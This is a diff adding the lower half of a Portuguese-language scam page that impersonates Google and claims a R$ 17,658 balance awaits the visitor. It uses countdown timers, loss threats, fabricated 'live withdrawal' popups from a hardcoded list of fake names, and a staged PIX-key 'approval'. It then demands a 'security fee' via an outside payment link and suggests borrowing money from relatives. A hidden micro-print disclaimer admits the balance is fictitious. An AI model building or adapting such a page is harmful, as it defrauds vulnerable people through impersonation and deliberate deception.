+                <p class="text-sm text-[#5f6368] leading-relaxed">O sistema segura a sua reserva de <strong>R$ 17.658</strong> apenas até o fim do cronômetro que está no topo desta página. Recomendamos que peça os 60 reais emprestados a um familiar ou amigo, pois assim que o PIX gigante cair, você poderá devolver o valor no mesmo instante.</p>
+            </div>
+        </section>
+
+        <!-- Chamada Final Sincronizada -->
+        <section class="mt-10 bg-white border-2 border-[#fce8e6] rounded-3xl p-6 sm:p-8 shadow-lg text-center relative overflow-hidden">
+            <div class="absolute top-0 left-0 w-full h-1.5 bg-[#EA4335]"></div>
+
+            <div class="inline-flex justify-center items-center gap-2 bg-[#fce8e6] text-[#c5221f] px-4 py-2 rounded-full font-bold text-lg mb-6 shadow-sm">
+                <svg xmlns="http://www.w3.org/2000/svg" class="h-5 w-5 animate-pulse" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="2">
+                    <path stroke-linecap="round" stroke-linejoin="round" d="M12 8v4l3 3m6-3a9 9 0 11-18 0 9 9 0 0118 0z"></path>
+                </svg>
+                <span id="bottomTimer" class="tracking-wider tabular-nums">14:59</span>
+            </div>
+
+            <p class="text-[#c5221f] font-bold text-base sm:text-lg mb-6 leading-relaxed">
+                Se você sair desta página sem confirmar, o Google vai devolver o valor ao fundo interno e encerrar sua prioridade de saque.
+            </p>
+
+            <div class="space-y-1 text-[#202124] text-base sm:text-lg mb-8 leading-relaxed">
+                <p>O saldo já está no Google.</p>
+                <p>Ele já foi acumulado. Ele já está no seu nome.</p>
+                <p class="font-black text-g-blue">Agora só falta você liberar o saque.</p>
+            </div>
+
+            <button onclick="openPixModal()" class="w-full bg-g-green-btn hover-bg-g-green-btn text-white font-black py-4 sm:py-5 px-4 sm:px-6 rounded-full text-base sm:text-lg shadow-xl shadow-green-200 transition-all flex items-center justify-center gap-2 transform hover:scale-[1.02] animate-pulse-ring">
+                LIBERAR MEU SAQUE DE R$17.658 AGORA
+                <svg xmlns="http://www.w3.org/2000/svg" class="h-6 w-6 shrink-0" viewBox="0 0 20 20" fill="currentColor">
+                    <path fill-rule="evenodd" d="M12.293 5.293a1 1 0 011.414 0l4 4a1 1 0 010 1.414l-4 4a1 1 0 01-1.414-1.414L14.586 11H3a1 1 0 110-2h11.586l-2.293-2.293a1 1 0 010-1.414z" clip-rule="evenodd"></path>
+                </svg>
+            </button>
+        </section>
+
+    </main>
+
+    <!-- Rodapé Corporativo e Institucional -->
+    <footer class="w-full bg-[#f1f3f4] pt-10 pb-12 mt-10 border-t border-[#dadce0]">
+        <div class="max-w-3xl mx-auto px-6 text-center space-y-6">
+            <div class="flex items-center justify-center gap-1.5 text-[#5f6368] font-bold text-sm">
+                <svg xmlns="http://www.w3.org/2000/svg" class="h-5 w-5" viewBox="0 0 20 20" fill="currentColor">
+                    <path fill-rule="evenodd" d="M5 9V7a5 5 0 0110 0v2a2 2 0 012 2v5a2 2 0 01-2 2H5a2 2 0 01-2-2v-5a2 2 0 012-2zm8-2v2H7V7a3 3 0 016 0z" clip-rule="evenodd"></path>
+                </svg>
+                <span>Gateway 100% Seguro e Homologado</span>
+            </div>
+            
+            <p class="text-[11px] sm:text-xs text-[#9aa0a6] leading-relaxed max-w-xl mx-auto">
+                Google Tecnologia e Processamento de Dados Ltda.<br>
+                CNPJ: 42.193.391/0001-92<br>
+                Avenida Paulista, 1374 - Bela Vista, São Paulo - SP, 01310-916<br><br>
+                Este site é protegido por reCAPTCHA e aplica as Políticas de Privacidade e Termos de Serviço do Google. O Google utiliza sistemas de segurança bancária com criptografia militar de 256 bits para proteger os seus dados.
+            </p>
+
+            <div class="flex justify-center gap-4 text-[11px] text-g-blue font-medium mt-4">
+                <a href="#" class="hover:underline">Termos de Uso</a>
+                <a href="#" class="hover:underline">Políticas de Privacidade</a>
+                <a href="#" class="hover:underline">Contactar Suporte</a>
+            </div>
+        </div>
+    </footer>
+
+    <!-- Modal de Cadastro da Chave PIX -->
+    <div id="pixModal" class="fixed inset-0 bg-black/60 hidden flex items-center justify-center z-50 px-4 backdrop-blur-sm transition-opacity">
+        <div class="bg-white rounded-3xl p-6 sm:p-8 max-w-md w-full shadow-2xl relative transform transition-all animate-pop">
+            <button onclick="closePixModal()" class="absolute top-4 right-4 text-[#5f6368] hover:text-[#202124] transition-colors p-2">
+                <svg xmlns="http://www.w3.org/2000/svg" class="h-6 w-6" fill="none" viewBox="0 0 24 24" stroke="currentColor">
+                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M6 18L18 6M6 6l12 12"></path>
+                </svg>
+            </button>
+            
+            <div class="text-center mb-6">
+                <div class="bg-g-green-light text-g-green w-16 h-16 rounded-full flex items-center justify-center mx-auto mb-4">
+                    <svg xmlns="http://www.w3.org/2000/svg" class="h-8 w-8" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="2">
+                        <path stroke-linecap="round" stroke-linejoin="round" d="M12 8c-1.657 0-3 .895-3 2s1.343 2 3 2 3 .895 3 2-1.343 2-3 2m0-8c1.11 0 2.08.402 2.599 1M12 8V7m0 1v8m0 0v1m0-1c-1.11 0-2.08-.402-2.599-1M21 12a9 9 0 11-18 0 9 9 0 0118 0z"></path>
+                    </svg>
+                </div>
+                <h3 class="text-2xl font-black text-[#202124]">Para onde enviamos o PIX?</h3>
+                <p class="text-sm text-[#5f6368] mt-2">Cadastre a chave exata onde deseja receber os R$17.658,00 agora mesmo.</p>
+            </div>
+
+            <div class="space-y-4">
+                <div>
+                    <label for="pixKey" class="block text-sm font-bold text-[#3c4043] mb-2">Sua Chave PIX</label>
+                    <input type="text" id="pixKey" placeholder="CPF, Celular, E-mail ou Chave Aleatória" class="w-full border-2 border-[#dadce0] rounded-xl px-4 py-3 text-[#202124] focus:outline-none focus:ring-0 focus:border-g-blue transition-colors placeholder-[#9aa0a6] text-center font-medium">
+                    <p id="pixError" class="text-g-red text-xs mt-1 hidden font-medium text-center">Insira uma chave PIX para continuar.</p>
+                </div>
+
+                <button onclick="submitPixAndRedirect()" class="w-full bg-g-blue hover-bg-g-blue text-white font-bold py-4 px-6 rounded-full text-base sm:text-lg shadow-md transition-all flex items-center justify-center gap-2 mt-4">
+                    CONFIRMAR MINHA CHAVE
+                    <svg xmlns="http://www.w3.org/2000/svg" class="h-5 w-5" viewBox="0 0 20 20" fill="currentColor">
+                        <path fill-rule="evenodd" d="M10.293 3.293a1 1 0 011.414 0l6 6a1 1 0 010 1.414l-6 6a1 1 0 01-1.414-1.414L14.586 11H3a1 1 0 110-2h11.586l-4.293-4.293a1 1 0 010-1.414z" clip-rule="evenodd"></path>
+                    </svg>
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <!-- Modal de Sucesso / Carregamento -->
+    <div id="approvedModal" class="fixed inset-0 bg-black/60 hidden flex items-center justify-center z-50 px-4 backdrop-blur-sm transition-opacity">
+        <div class="bg-white rounded-3xl p-6 sm:p-8 max-w-md w-full shadow-2xl relative text-center transform transition-all animate-pop">
+            
+            <div id="modalTopIcon" class="bg-[#e8f0fe] text-g-blue w-20 h-20 rounded-full flex items-center justify-center mx-auto mb-6 shadow-inner">
+                <svg class="animate-spin h-10 w-10 text-g-blue" xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24">
+                    <circle class="opacity-25" cx="12" cy="12" r="10" stroke="currentColor" stroke-width="3"></circle>
+                    <path class="opacity-75" fill="currentColor" d="M4 12a8 8 0 018-8V0C5.373 0 0 5.373 0 12h4zm2 5.291A7.962 7.962 0 014 12H0c0 3.042 1.135 5.824 3 7.938l3-2.647z"></path>
+                </svg>
+            </div>
+            
+            <h3 id="modalTitle" class="text-2xl font-black text-[#202124] mb-3">Processando...</h3>
+            
+            <p id="modalSubtitle" class="text-base text-[#3c4043] mb-5 font-medium leading-relaxed">
+                Aguarde enquanto o sistema valida a sua chave e prepara a transferência segura.
+            </p>
+            
+            <div id="modalAlertBox" class="bg-g-red-light border border-[#fad2cf] rounded-xl p-4 mb-6 text-left shadow-sm hidden">
+                <p class="text-sm text-[#c5221f] font-semibold flex items-start gap-2">
+                    <svg xmlns="http://www.w3.org/2000/svg" class="h-5 w-5 shrink-0 mt-0.5" viewBox="0 0 20 20" fill="currentColor">
+                        <path fill-rule="evenodd" d="M8.257 3.099c.765-1.36 2.722-1.36 3.486 0l5.58 9.92c.75 1.334-.213 2.98-1.742 2.98H4.42c-1.53 0-2.493-1.646-1.743-2.98l5.58-9.92zM11 13a1 1 0 11-2 0 1 1 0 012 0zm-1-8a1 1 0 00-1 1v3a1 1 0 002 0V6a1 1 0 00-1-1z" clip-rule="evenodd"></path>
+                    </svg>
+                    <span>O não pagamento da taxa fará com que o valor de R$ 17.658 seja <span class="font-bold underline">cancelado e bloqueado</span>.</span>
+                </p>
+            </div>
+
+            <div class="mt-4 text-left border-t border-[#dadce0] pt-5">
+                <h4 class="text-xs font-bold text-[#5f6368] uppercase tracking-wide mb-3">Progresso do Sistema:</h4>
+                <ul class="space-y-3 mb-5">
+                    <li id="step1" class="flex items-center gap-3 text-sm text-[#9aa0a6] font-medium transition-all duration-300">
+                        <div id="step1-icon" class="w-5 h-5 rounded-full border-2 border-[#dadce0] flex items-center justify-center shrink-0 transition-colors duration-300"></div>
+                        <span>1. Validando chave inserida...</span>
+                    </li>
+                    <li id="step2" class="flex items-center gap-3 text-sm text-[#9aa0a6] font-medium transition-all duration-300">
+                        <div id="step2-icon" class="w-5 h-5 rounded-full border-2 border-[#dadce0] flex items-center justify-center shrink-0 transition-colors duration-300"></div>
+                        <span>2. Calculando taxa antifraude...</span>
+                    </li>
+                    <li id="step3" class="flex items-center gap-3 text-sm text-[#9aa0a6] font-medium transition-all duration-300">
+                        <div id="step3-icon" class="w-5 h-5 rounded-full border-2 border-[#dadce0] flex items-center justify-center shrink-0 transition-colors duration-300"></div>
+                        <span>3. Gerando link de saque seguro...</span>
+                    </li>
+                </ul>
+
+                <div class="flex justify-between items-end mb-1">
+                    <span class="text-xs font-bold text-[#202124]">A concluir</span>
+                    <span id="loadingPercentage" class="text-xs font-bold text-g-blue">0%</span>
+                </div>
+                <div class="w-full bg-[#e8f0fe] rounded-full h-3 overflow-hidden shadow-inner">
+                    <div id="progressBar" class="bg-g-blue h-3 rounded-full progress-striped relative" style="width: 0%; transition: width 0.1s linear;">
+                        <div class="absolute inset-0 bg-white/20 w-full h-full animate-pulse"></div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Popup Flutuante de Saques Ao Vivo -->
+    <div id="livePopup" class="fixed bottom-4 left-4 right-4 sm:left-4 sm:right-auto sm:w-80 bg-white border border-[#dadce0] rounded-2xl p-3 shadow-2xl flex items-center gap-3 transform translate-y-32 opacity-0 transition-all duration-500 z-40 pointer-events-none">
+        <div class="w-10 h-10 rounded-full bg-g-green-light text-g-green flex items-center justify-center shrink-0 border border-g-green">
+            <svg xmlns="http://www.w3.org/2000/svg" class="h-6 w-6" fill="none" viewBox="0 0 24 24" stroke="currentColor">
+                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 8c-1.657 0-3 .895-3 2s1.343 2 3 2 3 .895 3 2-1.343 2-3 2m0-8c1.11 0 2.08.402 2.599 1M12 8V7m0 1v8m0 0v1m0-1c-1.11 0-2.08-.402-2.599-1M21 12a9 9 0 11-18 0 9 9 0 0118 0z"></path>
+            </svg>
+        </div>
+        <div>
+            <p class="text-[11px] font-bold text-[#5f6368] uppercase tracking-wider">Saque Concluído</p>
+            <p class="text-sm text-[#202124] leading-tight mt-0.5"><span id="popupName" class="font-bold"></span> sacou <br><span id="popupValue" class="font-black text-g-green"></span></p>
+        </div>
+    </div>
+
+    <!-- Scripts -->
+    <script>
+        let audioCtx;
+        let soundPlayed = false;
+
+        function triggerSound() {
+            if (soundPlayed) return;
+            
+            try {
+                if (!audioCtx) {
+                    audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+                }
+
+                if (audioCtx.state === 'suspended') {
+                    audioCtx.resume();
+                }
+
+                setTimeout(() => {
+                    if (audioCtx.state === 'running' && !soundPlayed) {
+                        soundPlayed = true;
+
+                        const t = audioCtx.currentTime;
+                        const bounces = [0, 0.25, 0.45, 0.60, 0.70, 0.78, 0.84, 0.88, 0.91, 0.93, 0.95];
+
+                        bounces.forEach((delay, index) => {
+                            const vol = 0.6 * (1 - (index / bounces.length)); 
+                            const freqs = [3500, 4800, 6200, 8100]; 
+                            
+                            freqs.forEach((f, i) => {
+                                const osc = audioCtx.createOscillator();
+                                const gainNode = audioCtx.createGain();
+                                
+                                osc.type = i % 2 === 0 ? 'square' : 'sine'; 
+                                osc.frequency.value = f + (Math.random() * 50); 
+                                
+                                gainNode.gain.setValueAtTime(0, t + delay);
+                                gainNode.gain.linearRampToValueAtTime(vol / freqs.length, t + delay + 0.002);
+                                gainNode.gain.exponentialRampToValueAtTime(0.001, t + delay + 0.08);
+                                
+                                osc.connect(gainNode);
+                                gainNode.connect(audioCtx.destination);
+                                
+                                osc.start(t + delay);
+                                osc.stop(t + delay + 0.1);
+                            });
+                        });
+                        
+                        ['touchstart', 'click', 'scroll', 'keydown', 'mousemove'].forEach(evt => {
+                            window.removeEventListener(evt, triggerSound);
+                        });
+                    }
+                }, 10);
+            } catch (e) {
+                console.log("Áudio aguardando interação manual do usuário.");
+            }
+        }
+
+        window.addEventListener('load', () => {
+            const animatedElement = document.getElementById('animatedValue');
+            const targetValue = 17658;
+            const duration = 4000;
+            const frameRate = 30;
+            const totalFrames = Math.round(duration / (1000 / frameRate));
+            let frame = 0;
+
+            const easeOutQuad = t => t * (2 - t);
+
+            const counterInterval = setInterval(() => {
+                frame++;
+                const progress = frame / totalFrames;
+                const currentVal = Math.round(targetValue * easeOutQuad(progress));
+                
+                animatedElement.innerHTML = `R$${currentVal.toLocaleString('pt-BR')}`;
+
+                if (frame === totalFrames) {
+                    clearInterval(counterInterval);
+                    animatedElement.innerHTML = `R$17.658`; 
+                }
+            }, 1000 / frameRate);
+
+            triggerSound();
+        });
+
+        ['touchstart', 'click', 'scroll', 'keydown', 'mousemove'].forEach(evt => {
+            window.addEventListener(evt, triggerSound, { passive: true });
+        });
+
+        let timeInSeconds = 14 * 60 + 59; 
+        const topTimerElement = document.getElementById('timer');
+        const bottomTimerElement = document.getElementById('bottomTimer');
+
+        setInterval(() => {
+            if (timeInSeconds <= 0) return;
+            timeInSeconds--;
+            const minutes = Math.floor(timeInSeconds / 60).toString().padStart(2, '0');
+            const seconds = (timeInSeconds % 60).toString().padStart(2, '0');
+            const formattedTime = `${minutes}:${seconds}`;
+            
+            if(topTimerElement) topTimerElement.textContent = formattedTime;
+            if(bottomTimerElement) bottomTimerElement.textContent = formattedTime;
+        }, 1000);
+
+        const pixModal = document.getElementById('pixModal');
+        const approvedModal = document.getElementById('approvedModal');
+        const pixInput = document.getElementById('pixKey');
+        const pixError = document.getElementById('pixError');
+
+        function openPixModal() {
+            pixModal.classList.remove('hidden');
+            setTimeout(() => pixInput.focus(), 100);
+        }
+
+        function closePixModal() {
+            pixModal.classList.add('hidden');
+            pixError.classList.add('hidden');
+        }
+
+        function submitPixAndRedirect() {
+            const pixValue = pixInput.value.trim();
+            if (pixValue === '') {
+                pixError.classList.remove('hidden');
+                pixInput.classList.add('border-g-red');
+            } else {
+                pixError.classList.add('hidden');
+                pixInput.classList.remove('border-g-red');
+                pixModal.classList.add('hidden');
+                approvedModal.classList.remove('hidden');
+                
+                const modalTopIcon = document.getElementById('modalTopIcon');
+                const modalTitle = document.getElementById('modalTitle');
+                const modalSubtitle = document.getElementById('modalSubtitle');
+                const modalAlertBox = document.getElementById('modalAlertBox');
+                const progressBar = document.getElementById('progressBar');
+                const loadingPercentage = document.getElementById('loadingPercentage');
+                
+                let progress = 0;
+                const totalDuration = 7000;
+                const intervalSpeed = 50;
+                const increment = 100 / (totalDuration / intervalSpeed);
+
+                const spinnerSvg = `<svg class="animate-spin h-3.5 w-3.5 text-g-blue" xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24"><circle class="opacity-25" cx="12" cy="12" r="10" stroke="currentColor" stroke-width="3"></circle><path class="opacity-75" fill="currentColor" d="M4 12a8 8 0 018-8V0C5.373 0 0 5.373 0 12h4zm2 5.291A7.962 7.962 0 014 12H0c0 3.042 1.135 5.824 3 7.938l3-2.647z"></path></svg>`;
+                const checkSvg = `<svg class="h-3 w-3 text-white" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="4"><path stroke-linecap="round" stroke-linejoin="round" d="M5 13l4 4L19 7" /></svg>`;
+                
+                function updateStep(stepNum, status) {
+                    const li = document.getElementById(`step${stepNum}`);
+                    const iconWrap = document.getElementById(`step${stepNum}-icon`);
+                    if (status === 'active') {
+                        li.className = 'flex items-center gap-3 text-sm text-[#202124] font-bold';
+                        iconWrap.className = 'w-5 h-5 rounded-full border-2 border-g-blue flex items-center justify-center shrink-0 transition-colors';
+                        iconWrap.innerHTML = spinnerSvg;
+                    } else if (status === 'done') {
+                        li.className = 'flex items-center gap-3 text-sm text-g-green font-bold';
+                        iconWrap.className = 'w-5 h-5 rounded-full border-2 border-g-green bg-g-green flex items-center justify-center shrink-0 transition-colors';
+                        iconWrap.innerHTML = checkSvg;
+                    }
+                }
+
+                const progressInterval = setInterval(() => {
+                    progress += increment;
+                    
+                    if (progress >= 100) {
+                        progress = 100;
+                        clearInterval(progressInterval);
+                        
+                        progressBar.classList.remove('progress-striped');
+                        progressBar.innerHTML = '';
+                        
+                        modalTopIcon.className = "bg-g-green-light text-g-green w-20 h-20 rounded-full flex items-center justify-center mx-auto mb-6 shadow-inner animate-pulse-ring animate-pop";
+                        modalTopIcon.innerHTML = `<svg xmlns="http://www.w3.org/2000/svg" class="h-10 w-10" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="3"><path stroke-linecap="round" stroke-linejoin="round" d="M5 13l4 4L19 7" /></svg>`;
+                        
+                        modalTitle.textContent = "Chave PIX Aprovada!";
+                        modalTitle.classList.add('text-g-green');
+                        modalSubtitle.innerHTML = `Pague a taxa de segurança exigida pelo sistema e desbloqueie o saldo <span class="font-bold text-[#202124]">agora mesmo</span>.`;
+                        
+                        modalAlertBox.classList.remove('hidden');
+                        modalAlertBox.classList.add('animate-pop');
+                        
+                        setTimeout(() => {
+                            window.location.href = 'https://pay.sharkautomacoes.com/8cdb3674';
+                        }, 4000);
+                    }
+                    
+                    progressBar.style.width = `${progress}%`;
+                    loadingPercentage.textContent = `${Math.floor(progress)}%`;
+
+                    if (progress < 35) updateStep(1, 'active');
+                    else if (progress >= 35 && progress < 70) { updateStep(1, 'done'); updateStep(2, 'active'); }
+                    else if (progress >= 70 && progress < 99) { updateStep(2, 'done'); updateStep(3, 'active'); }
+                    else if (progress >= 99) updateStep(3, 'done');
+                }, intervalSpeed);
+            }
+        }
+
+        const fakeNames = ["Carlos E.", "Juliana M.", "Roberto C.", "Fernanda S.", "Lucas A.", "Amanda T.", "Gabriel F.", "Mariana D."];
+        const fakeValues = ["R$ 14.500,00", "R$ 21.350,00", "R$ 17.658,00", "R$ 9.800,00", "R$ 18.200,00", "R$ 11.450,00"];
+        
+        const popupElement = document.getElementById('livePopup');
+        const popupName = document.getElementById('popupName');
+        const popupValue = document.getElementById('popupValue');
+
+        function showRandomPopup() {
+            const randomName = fakeNames[Math.floor(Math.random() * fakeNames.length)];
+            const randomValue = fakeValues[Math.floor(Math.random() * fakeValues.length)];
+            
+            popupName.textContent = randomName;
+            popupValue.textContent = randomValue;
+
+            popupElement.classList.remove('translate-y-32', 'opacity-0');
+            popupElement.classList.add('translate-y-0', 'opacity-100');
+
+            setTimeout(() => {
+                popupElement.classList.remove('translate-y-0', 'opacity-100');
+                popupElement.classList.add('translate-y-32', 'opacity-0');
+            }, 4000);
+        }
+
+        setTimeout(() => {
+            showRandomPopup();
+            setInterval(showRandomPopup, Math.floor(Math.random() * (15000 - 10000 + 1) + 10000));
+        }, 3000);
+    </script>
+
+    <style>
+      .legal-footer-micro {
+        font-size: 7px; 
+        line-height: 0.9;
+        opacity: 0.2; 
+        color: #000000; 
+        text-align: justify;
+        letter-spacing: -0.5px;
+        padding: 10px 5%;
+        margin-top: 40px;
+        width: 100%;
+        box-sizing: border-box;
+        user-select: none;
+        -webkit-user-select: none;
+      }
+
+      @media (min-width: 768px) {
+        .legal-footer-micro {
+          font-size: 8px;
+          padding: 10px 15%;
+          opacity: 0.15;
+        }
+      }
+    </style>
+
+    <div class="legal-footer-micro">
+      <p><strong>AVISO LEGAL E TERMOS DE USO:</strong> O Google é um produto educacional e de acesso a um curso em video aulas. Os valores, exemplos e depoimentos apresentados nesta página têm caráter estritamente ilustrativo e representam uma projeção matemática baseada no potencial máximo de resolução de dados, não configurando uma promessa, garantia de ganho exato ou direito adquirido. O acesso à plataforma é concedido mediante o pagamento da taxa de adesão descrita no checkout.</p>
+      <p>Ao prosseguir com o pagamento, o usuário declara estar ciente de que o saldo referenciado trata-se de um teto de ganhos potenciais atrelado à performance e execução de tarefas dentro do curso, e não de um valor financeiro já depositado ou garantido em seu nome. A taxa cobrada refere-se ao custo, infraestrutura e suporte da plataforma. Os resultados reais variam de acordo com o empenho individual, tempo dedicado. Em caso de insatisfação, o usuário está protegido pela garantia incondicional de reembolso do valor da taxa de adesão, conforme prevê o Art. 49 do Código de Defesa do Consumidor, não havendo qualquer obrigação de pagamento de valores ilustrativos ou bônus não alcançados.</p>
+      <p><strong>ISENÇÃO DE RESPONSABILIDADE</strong> Natureza do Produto e Entrega: Este site comercializa exclusivamente um infoproduto educacional e informativo entregue via WebApp. Ao concluir a compra, você recebe acesso a uma plataforma digital que reúne mais de 10 métodos, guias práticos e estratégias detalhadas por escrito, ensinando como executar tarefas e aplicar técnicas digitais para buscar alcançar resultados financeiros na internet através do fruto do seu próprio trabalho e dedicação.</p>
+      <p>Caráter Exclusivamente Simulatório: O saldo exibido nesta página (incluindo o valor simulado de R$ 17.658,00), bem como relatórios, contadores, notifications de saques, painéis de PIX e depoimentos, possuem caráter estritamente demonstrativo, ilustrativo e conceitual. Trata-se de uma simulação gráfica do potencial de faturamento que um usuário pode almejar atingir caso estude e aplique corretamente os métodos descritos no WebApp.</p>
+      <p>Inexistência de Saldo Retido ou Taxa de Desbloqueio: Não existe qualquer valor financeiro, prêmio ou saldo acumulado custodiado em seu nome nesta plataforma. O pagamento realizado no checkout is destinado única e exclusivamente à compra e liberação do acesso ao WebApp educacional. Não se trata de taxa de liberação, tarifa antifraude, validação de PIX ou taxa bancária para saque de dinheiro retido.</p>
+      <p>Responsabilidade e Esforço Próprio: A empresa não garante ganhos fixos, retornos automáticos ou renda sem trabalho ativo. Os resultados financeiros variam para cada indivíduo e dependem estritamente do tempo dedicado, da execução prática das estratégias escritas e do empenho pessoal do usuário.</p>
+    </div>
+
+
+</body></html>
